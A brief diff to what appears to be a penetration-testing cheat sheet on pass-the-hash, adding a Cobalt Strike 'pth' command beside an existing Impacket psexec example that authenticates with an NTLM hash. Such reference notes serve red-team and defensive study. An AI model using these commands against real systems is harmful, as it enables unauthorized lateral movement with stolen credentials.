@@ -66,4 +66,8 @@ https://github.com/byt3bl33d3r/pth-toolkit
 `proxychains python ./psexec.py user@host -hashes hash`
 
 
+# Cobalt Strike
 
+- Use the `pth` command
+
+`pth <domain\user> <NTLM hash>`
